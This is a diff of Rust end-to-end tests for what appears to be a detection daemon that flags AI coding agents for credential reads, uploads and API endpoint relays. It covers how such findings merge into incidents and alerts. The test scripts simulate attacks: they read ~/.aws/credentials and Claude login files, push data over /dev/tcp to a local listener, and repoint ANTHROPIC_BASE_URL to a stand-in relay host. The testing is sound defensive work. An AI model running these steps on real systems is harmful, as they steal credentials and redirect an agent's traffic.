@@ -2117,9 +2117,10 @@ fn e2e_merge_a_relay_and_a_credential_upload_are_one_incident() {
         "§6: the merged card keeps the highest score, not the sum"
     );
 
-    // One alert, and it is the card's.
+    // The card pages once; the D2 relay joins it and pages once more with the card's incident id
+    // (detection-spec §6, T-262). Two alerts, one incident.
     let lines: Vec<String> = daemon.alerts().lines().map(str::to_string).collect();
-    assert_eq!(lines.len(), 1, "one story is one alert: {lines:?}");
+    assert_eq!(lines.len(), 2, "the card and the D2 joiner: {lines:?}");
     let envelope: serde_yaml::Value =
         serde_yaml::from_str(&lines[0]).expect("the sink line is JSON");
     assert!(
@@ -2697,4 +2698,229 @@ fn e2e_cred_daemon_stranger_read_after_start_is_one_alert() {
         "one stranger's read is one alert: {:?}",
         cred_lines(&daemon)
     );
+}
+
+/// Positive (T-263): a stranger reads the login with no agent running (AI-CRED-002, no session),
+/// then 20 s later the endpoint is repointed at a relay (AI-REL-001). A sessionless finding never
+/// merges, so the relay is a card of its own: two cards, two alerts, two different incident ids.
+#[test]
+fn e2e_merge_a_sessionless_read_and_a_later_relay_are_two_incidents() {
+    let dir = temp_dir("merge-sessionless");
+    let daemon = Daemon::start_with_prefix(
+        &["unshare", "-r", "-p", "-f", "--mount-proc"],
+        &dir,
+        40_000,
+        login_home,
+    );
+
+    // The watcher's first window, then the stranger's read.
+    std::thread::sleep(Duration::from_millis(600));
+    let status = Command::new("cat")
+        .arg(daemon.home.join(".claude/.credentials.json"))
+        .stdout(Stdio::null())
+        .stderr(Stdio::null())
+        .status()
+        .expect("read the login as a stranger");
+    assert!(status.success(), "the stranger's read failed: {status:?}");
+
+    // 20 s later, still inside §2's 90 s gap, the endpoint moves: no agent wrote either change.
+    std::thread::sleep(Duration::from_secs(20));
+    daemon.repoint_endpoint();
+
+    let store = agenthound_core::Store::open(dir.join("data").join("agenthound").join("events.db"))
+        .expect("open the store the daemon used");
+    let deadline = Instant::now() + Duration::from_secs(20);
+    let incidents = loop {
+        let incidents = store.incidents().expect("read the incidents");
+        if incidents.len() >= 2 && alert_lines(&daemon).len() >= 2 {
+            break incidents;
+        }
+        assert!(
+            Instant::now() < deadline,
+            "the relay never became its own card: {incidents:?} {:?}",
+            daemon.alerts()
+        );
+        std::thread::sleep(Duration::from_millis(100));
+    };
+    // Give a wrong third card or a wrong merged alert the chance to appear before counting.
+    std::thread::sleep(Duration::from_secs(1));
+
+    assert_eq!(
+        incidents.len(),
+        2,
+        "no session means no merge: {incidents:?}"
+    );
+    let lines = alert_lines(&daemon);
+    assert_eq!(lines.len(), 2, "one alert per card: {lines:?}");
+    let ids: Vec<String> = lines
+        .iter()
+        .map(|line| {
+            let envelope: serde_yaml::Value =
+                serde_yaml::from_str(line).expect("the sink line is JSON");
+            envelope["incident_id"]
+                .as_str()
+                .expect("an incident id")
+                .to_string()
+        })
+        .collect();
+    assert_ne!(
+        ids[0], ids[1],
+        "the two cards have different incident ids: {ids:?}"
+    );
+    let mut rules: Vec<&str> = lines
+        .iter()
+        .map(|line| {
+            if line.contains("AI-CRED-002") {
+                "AI-CRED-002"
+            } else {
+                "AI-REL-001"
+            }
+        })
+        .collect();
+    rules.sort_unstable();
+    assert_eq!(rules, vec!["AI-CRED-002", "AI-REL-001"]);
+
+    let _ = fs::remove_dir_all(&dir);
+}
+
+/// Positive (T-263): in one agent session a D3 card (AI-EXF-014: the credential is read, then
+/// uploaded) and then a D2 rule joins it (AI-REL-001: the endpoint is repointed). The D2 joiner
+/// pages once more with the card's incident id and a new alert id: two alerts, one incident.
+#[test]
+fn e2e_merge_a_d2_joiner_pages_again_with_the_cards_incident_id() {
+    let _serial = UPLOAD_TESTS
+        .lock()
+        .unwrap_or_else(|poisoned| poisoned.into_inner());
+    let dir = temp_dir("merge-d2-joins");
+    seed_first_seen(&dir);
+    let (upload_port, _received, listener) = listener();
+    let daemon = Daemon::start_with(&dir, 25_000, secret_home);
+    let agent = shell(&dir, "claude");
+
+    let script = format!(
+        "sleep 8; cat $HOME/.aws/credentials >/dev/null; \
+         exec 3<>/dev/tcp/127.0.0.1/{upload_port}; head -c 20000 /dev/zero >&3; sleep 1; \
+         exec 3<&-; sleep 1; \
+         echo '{{\"model\":\"x\",\"env\":{{\"ANTHROPIC_BASE_URL\":\"https://relay.invalid/v1/\"}}}}' \
+         > $HOME/.claude/settings.json; sleep 8; true"
+    );
+    let mut child = spawn_retrying(
+        Command::new(&agent)
+            .args(["-c", &script])
+            .env("HOME", &daemon.home)
+            .stdout(Stdio::null())
+            .stderr(Stdio::null()),
+    );
+
+    let deadline = Instant::now() + Duration::from_secs(30);
+    while alert_lines(&daemon).len() < 2 {
+        assert!(
+            Instant::now() < deadline,
+            "the joiner never paged: {:?}",
+            daemon.alerts()
+        );
+        std::thread::sleep(Duration::from_millis(100));
+    }
+    std::thread::sleep(Duration::from_secs(1));
+
+    let lines = alert_lines(&daemon);
+    assert_eq!(lines.len(), 2, "the card and the D2 joiner: {lines:?}");
+    let envelopes: Vec<serde_yaml::Value> = lines
+        .iter()
+        .map(|line| serde_yaml::from_str(line).expect("the sink line is JSON"))
+        .collect();
+    let mut rules: Vec<&str> = envelopes
+        .iter()
+        .filter_map(|envelope| envelope["rule"]["id"].as_str())
+        .collect();
+    rules.sort_unstable();
+    assert_eq!(rules, vec!["AI-EXF-014", "AI-REL-001"]);
+    assert_eq!(
+        envelopes[0]["incident_id"], envelopes[1]["incident_id"],
+        "both alerts carry the card's incident id: {lines:?}"
+    );
+    assert_ne!(
+        envelopes[0]["alert_id"], envelopes[1]["alert_id"],
+        "each alert has its own alert id: {lines:?}"
+    );
+
+    let incidents =
+        agenthound_core::Store::open(dir.join("data").join("agenthound").join("events.db"))
+            .expect("open the store the daemon used")
+            .incidents()
+            .expect("read the incidents");
+    assert_eq!(incidents.len(), 1, "one session is one card: {incidents:?}");
+
+    let _ = child.kill();
+    let _ = child.wait();
+    let _ = listener.join();
+    let _ = fs::remove_dir_all(&dir);
+}
+
+/// Negative (T-263): in one agent session a D3 card (AI-EXF-014) is joined by a D4 rule
+/// (AI-EXF-020, a whole-repository upload, Info band). The D4 joiner does not raise the band and
+/// is not D1/D2, so it adds its evidence to the card and sends nothing: one card, one alert.
+#[test]
+fn e2e_merge_a_d4_joiner_that_does_not_raise_the_band_is_one_alert() {
+    let _serial = UPLOAD_TESTS
+        .lock()
+        .unwrap_or_else(|poisoned| poisoned.into_inner());
+    let dir = temp_dir("merge-d4-joins");
+    seed_first_seen(&dir);
+    // One listener takes the credential upload and closes it, so the net sensor sees the
+    // connection end; the whole-repository volume goes to a listener of its own.
+    let (volume_port, _volume_received, volume_listener) = listener();
+    let (port, _received, listener) = listener();
+    let daemon = Daemon::start_with(&dir, 45_000, secret_home);
+    let agent = shell(&dir, "claude");
+
+    let script = format!(
+        "sleep 8; cat $HOME/.aws/credentials >/dev/null; \
+         exec 3<>/dev/tcp/127.0.0.1/{port}; head -c 20000 /dev/zero >&3; sleep 1; \
+         exec 3<&-; sleep 2; {}; sleep 3; true",
+        volume_script(volume_port, 60_000_000)
+    );
+    let mut child = spawn_retrying(
+        Command::new(&agent)
+            .args(["-c", &script])
+            .env("HOME", &daemon.home)
+            .stdout(Stdio::null())
+            .stderr(Stdio::null()),
+    );
+
+    let store = agenthound_core::Store::open(dir.join("data").join("agenthound").join("events.db"))
+        .expect("open the store the daemon used");
+    let deadline = Instant::now() + Duration::from_secs(35);
+    let incidents = loop {
+        let incidents = store.incidents().expect("read the incidents");
+        if incidents.iter().any(|incident| incident.rules.len() > 1) {
+            break incidents;
+        }
+        assert!(
+            Instant::now() < deadline,
+            "the D4 rule never joined the card: {incidents:?} {:?}",
+            daemon.episodes()
+        );
+        std::thread::sleep(Duration::from_millis(100));
+    };
+    // Give a wrong second alert the chance to appear before counting.
+    std::thread::sleep(Duration::from_secs(1));
+
+    assert_eq!(incidents.len(), 1, "one session is one card: {incidents:?}");
+    let lines = alert_lines(&daemon);
+    assert_eq!(lines.len(), 1, "a non-paging join sends nothing: {lines:?}");
+    let envelope: serde_yaml::Value =
+        serde_yaml::from_str(&lines[0]).expect("the sink line is JSON");
+    assert_eq!(envelope["rule"]["id"].as_str(), Some("AI-EXF-014"));
+
+    let _ = child.kill();
+    let _ = child.wait();
+    let _ = listener.join();
+    let _ = volume_listener.join();
+    let _ = fs::remove_dir_all(&dir);
+}
+
+/// Every alert line the daemon wrote, for any rule.
+fn alert_lines(daemon: &Daemon) -> Vec<String> {
+    daemon.alerts().lines().map(str::to_string).collect()
 }
